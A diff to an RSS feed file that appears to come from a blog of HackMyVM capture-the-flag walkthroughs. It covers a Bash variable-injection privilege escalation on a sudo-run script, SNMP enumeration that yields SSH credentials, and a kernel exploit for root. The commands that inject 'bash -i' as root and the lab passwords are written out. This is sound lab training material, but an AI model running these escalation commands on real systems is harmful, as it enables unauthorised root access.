+</span></span><span style="display:flex;"><span>        echo <span style="color:#e6db74">&#34;\$3 must be mazesec&#34;</span>
+</span></span><span style="display:flex;"><span>        exit
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">else</span>
+</span></span><span style="display:flex;"><span>        /bin/cp /usr/bin/mazesec $sandbox
+</span></span><span style="display:flex;"><span>        exec_<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$sandbox<span style="color:#e6db74">/mazesec&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;exec_&#34;</span> <span style="color:#f92672">]</span>;<span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>        exit
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>declare -- <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$2<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>$exec_
+</span></span></code></pre></div><!-- ![Script Source](/images/hmv/yuan113/mazesec.png) -->
+<p>The script creates a temporary directory using <code>mktemp</code>, changes into it, verifies that exactly three arguments are supplied, and checks that the third argument equals <code>mazesec</code>. If those checks pass, it copies <code>/usr/bin/mazesec</code> into the temporary directory and stores its path in the variable <code>exec_</code>.</p>
+<p>Before executing the binary, the script contains a single protection:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;exec_&#34;</span> <span style="color:#f92672">]</span>;<span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    exit
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span></code></pre></div><p>Finally, it executes:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>declare -- <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$2<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>$exec_
+</span></span></code></pre></div><p>Under normal conditions, the script behaves as expected.</p>
+<p><img alt="Normal Execution" loading="lazy" src="/images/hmv/yuan113/normal_test.png"></p>
+<p>The developer attempted to prevent users from overwriting the <code>exec_</code> variable by rejecting the literal string <code>exec_</code>. However, Bash array syntax bypasses this check.</p>
+<p>My first attempt used <code>exec_[</code>, which resulted in an error because the array syntax was incomplete.</p>
+<p><img alt="Failed Attempt" loading="lazy" src="/images/hmv/yuan113/not_close.png"></p>
+<p>Adding an index such as <code>-1</code> or <code>0</code> produces valid Bash syntax while still modifying the original variable.</p>
+<p><img alt="Successful Bypass" loading="lazy" src="/images/hmv/yuan113/close_exec.png"></p>
+<p>To verify code execution, I first replaced the command with <code>id</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /opt/113.sh <span style="color:#e6db74">&#39;exec_[-1]&#39;</span> id mazesec
+</span></span></code></pre></div><p>The output confirmed that the command was executed with root privileges.</p>
+<p><img alt="Root id" loading="lazy" src="/images/hmv/yuan113/id_work_asroot.png"></p>
+<p>Replacing <code>id</code> with an interactive shell resulted in a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /opt/113.sh <span style="color:#e6db74">&#39;exec_[-1]&#39;</span> <span style="color:#e6db74">&#39;bash -i&#39;</span> mazesec
+</span></span></code></pre></div><p><img alt="Root Shell" loading="lazy" src="/images/hmv/yuan113/root.png"></p>
+<p>After gaining root access, I recovered the root password from <code>/root</code>.</p>
+<p><img alt="Root Password" loading="lazy" src="/images/hmv/yuan113/root_passwd.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome:mMOq2WWONQiiY8TinSRF
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:9R3dosCkcEA3OQIzCoYO
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{user-21539141ad1bc8ab9d26420aecb2415b}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{root-9f283fe2f6363f99f80ed7f3f3c3cb19}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Helix - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/helix/</link>
       <pubDate>Sun, 05 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/helix/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.162.21.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.162.21.133&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access, and escalate privileges.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/helix/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.162.21.133 -- -A
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.162.21.133:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;[~] Starting Script(s)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;[&amp;gt;] Running script &amp;#34;nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -A&amp;#34; on ip 10.162.21.133
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;CPE: cpe:/o:linux:linux_kernel
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;notes&#34;&gt;Notes&lt;/h3&gt;
-&lt;p&gt;RustScan insisted SSH was the only TCP service. I reran it several times with the same result, so either RustScan was having a bad day, there really weren&amp;rsquo;t any other TCP ports, or the machine was trolling me.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Helix machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.162.21.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.162.21.133</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access, and escalate privileges.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/helix/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.162.21.133 -- -A
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.162.21.133:22
+</span></span><span style="display:flex;"><span>[~] Starting Script(s)
+</span></span><span style="display:flex;"><span>[&gt;] Running script &#34;nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -A&#34; on ip 10.162.21.133
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service Info:
+</span></span><span style="display:flex;"><span>OS: Linux
+</span></span><span style="display:flex;"><span>CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><h3 id="notes">Notes</h3>
+<p>RustScan insisted SSH was the only TCP service. I reran it several times with the same result, so either RustScan was having a bad day, there really weren&rsquo;t any other TCP ports, or the machine was trolling me.</p>
+<hr>
+<h3 id="full-udp-nmap-scan">Full UDP Nmap Scan</h3>
+<p>Running this Nmap command to search for all UDP ports.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap 10.162.21.133 -A -p- -sSCV -oN nmap/init_udp_all
+</span></span></code></pre></div><h3 id="results-1">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT    STATE         SERVICE REASON              VERSION
+</span></span><span style="display:flex;"><span>22/tcp  open          ssh     syn-ack ttl 64      OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
+</span></span><span style="display:flex;"><span>68/udp  open|filtered dhcpc   no-response
+</span></span><span style="display:flex;"><span>161/udp open          snmp    udp-response ttl 64 SNMPv1 server; net-snmp SNMPv3 server (public)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>snmp-netstat:
+</span></span><span style="display:flex;"><span>  TCP  0.0.0.0:22           0.0.0.0:0
+</span></span><span style="display:flex;"><span>  TCP  10.162.21.133:22     10.162.21.142:54996
+</span></span><span style="display:flex;"><span>  TCP  10.162.21.133:22     10.162.21.142:55012
+</span></span><span style="display:flex;"><span>  UDP  0.0.0.0:161          *:*
+</span></span><span style="display:flex;"><span>  UDP  10.0.2.15:68         *:*
+</span></span><span style="display:flex;"><span>  UDP  10.162.21.133:68     *:*
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>snmp-sysdescr:
+</span></span><span style="display:flex;"><span>Linux helix 6.12.74+deb13+1-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.12.74-2 (2026-03-08) x86_64
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>System uptime:
+</span></span><span style="display:flex;"><span>9m13.72s (55372 timeticks)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Interfaces:
+</span></span><span style="display:flex;"><span>- lo
+</span></span><span style="display:flex;"><span>- enp0s3
+</span></span><span style="display:flex;"><span>- enp0s8
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Running processes:
+</span></span><span style="display:flex;"><span>(systemd, cron, dbus-daemon, snmpd, sshd, dhcpcd, etc.)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>snmp-info:
+</span></span><span style="display:flex;"><span>enterprise: net-snmp
+</span></span><span style="display:flex;"><span>snmpEngineBoots: 16
+</span></span><span style="display:flex;"><span>snmpEngineTime: 9m14s
+</span></span></code></pre></div><p>The full process list returned by Nmap is omitted here since it is not particularly useful, but it confirmed that SNMP was exposing a large amount of system information.</p>
+<hr>
+<h2 id="snmp-enumeration">SNMP Enumeration</h2>
+<p>Using the default community string:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>snmpbulkwalk -c public -v2c 10.162.21.133
+</span></span></code></pre></div><h3 id="output">Output</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>SNMPv2-MIB::sysDescr.0 = STRING: Linux helix 6.12.74+deb13+1-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.12.74-2 (2026-03-08) x86_64
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysObjectID.0 = OID: NET-SNMP-MIB::netSnmpAgentOIDs.10
+</span></span><span style="display:flex;"><span>DISMAN-EVENT-MIB::sysUpTimeInstance = Timeticks: (161140) 0:26:51.40
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysContact.0 = STRING: Me:lixeh22 ## maybe they creds for ssh
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysName.0 = STRING: helix
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysLocation.0 = STRING: Sitting on the Dock of the Bay
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysServices.0 = INTEGER: 72
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORLastChange.0 = Timeticks: (0) 0:00:00.00
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.1 = OID: SNMP-FRAMEWORK-MIB::snmpFrameworkMIBCompliance
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.2 = OID: SNMP-MPD-MIB::snmpMPDCompliance
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.3 = OID: SNMP-USER-BASED-SM-MIB::usmMIBCompliance
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.4 = OID: SNMPv2-MIB::snmpMIB
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.5 = OID: SNMP-VIEW-BASED-ACM-MIB::vacmBasicGroup
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.6 = OID: TCP-MIB::tcpMIB
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.7 = OID: UDP-MIB::udpMIB
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.8 = OID: IP-MIB::ip
+</span></span><span style="display:flex;"><span>SNMPv2-MIB::sysORID.9 = OID: SNMP-NOTIFICATION-MIB::snmpNotifyFullCompliance
+</span></span></code></pre></div><p>The interesting finding is:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Me:lixeh22
+</span></span></code></pre></div><p>Maybe they creds for ssh.</p>
+<p><img alt="SNMP enumeration" loading="lazy" src="/images/hmv/helix/snmp.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="ssh-credentials">SSH Credentials</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Me:lixeh22
+</span></span></code></pre></div><p>SSH login works.</p>
+<p><img alt="SSH as me user" loading="lazy" src="/images/hmv/helix/ssh_as_me_user.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>I checked the available local users. Only <code>root</code> and <code>me</code> were present in <code>/etc/passwd</code>.</p>
+<p><img alt="Contents of /etc/passwd" loading="lazy" src="/images/hmv/helix/etc_passwd.png"></p>
+<p>Since there were no obvious misconfigurations to abuse, I checked the kernel version. The system was running an older kernel, making kernel exploits the next thing to investigate.</p>
+<p><img alt="Old kernel" loading="lazy" src="/images/hmv/helix/old_kernel.png"></p>
+<p>Two exploits came to mind: <strong>Dirty PageTable (DirtyFrag)</strong> and <strong>Copy-on-Write Fail (CopyFail)</strong>. DirtyFrag looked like the better candidate for this kernel version, so I tested it first.</p>
+<p>It worked immediately and provided a root shell.</p>
+<ul>
+<li><code>https://github.com/v4bel/dirtyfrag</code></li>
+</ul>
+<p><img alt="DirtyFrag exploit" loading="lazy" src="/images/hmv/helix/dirty_frag.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ssh
+</span></span><span style="display:flex;"><span>Username: Me
+</span></span><span style="display:flex;"><span>Password: lixeh22
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user
+</span></span><span style="display:flex;"><span>410e2fb19f61cbce630520b66368cf11d04934650ffecaac322c0acd6d7511ae
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root
+</span></span><span style="display:flex;"><span>3faf135eff748a201ff898b011c202bafb52ab89168ab90bae804d584a5e8565
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
